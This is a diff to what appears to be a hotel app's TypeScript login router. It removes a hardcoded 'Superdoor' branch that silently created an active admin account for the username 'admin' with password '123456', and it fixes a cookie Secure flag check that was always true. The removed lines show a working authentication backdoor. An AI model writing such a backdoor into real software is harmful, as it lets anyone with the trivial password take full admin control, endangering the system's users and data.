@@ -77,28 +77,8 @@ export const appRouter = router({
         try {
           console.log('[Auth] Checking login for user:', input.username);
           
-          let user = await db.getUserByUsername(input.username);
+          const user = await db.getUserByUsername(input.username);
           console.log('[Auth] User found in DB:', !!user);
-          
-          if (!user && input.username === 'admin' && input.password === '123456') {
-            console.log('[Auth] Superdoor activated - Creating admin user');
-            try {
-              const hashedPassword = await bcrypt.hash(input.password, 10);
-              await db.createUser({
-                username: 'admin',
-                passwordHash: hashedPassword,
-                email: 'admin@hotel.com',
-                name: 'Administrator',
-                role: 'admin',
-                loginMethod: 'password',
-                status: 'active',
-              });
-              user = await db.getUserByUsername(input.username);
-              console.log('[Auth] Admin user created via Superdoor');
-            } catch (error) {
-              console.error('[Auth] Superdoor creation failed:', error);
-            }
-          }
           
           if (!user) {
             console.log('[Auth] User not found:', input.username);
@@ -131,7 +111,9 @@ export const appRouter = router({
             role: user.role,
           });
           
-          const isSecure = ctx.req.headers['x-forwarded-proto'] === 'https' || ctx.req.secure || true;
+          const forwarded = ctx.req.headers['x-forwarded-proto'];
+          const proto = Array.isArray(forwarded) ? forwarded[0] : forwarded;
+          const isSecure = proto === 'https' || ctx.req.secure === true;
           const cookieString = `${COOKIE_NAME}=${token}; Path=/; HttpOnly; ${isSecure ? 'Secure; ' : ''}SameSite=Strict; Max-Age=604800`;
           ctx.res.setHeader('Set-Cookie', cookieString);
           
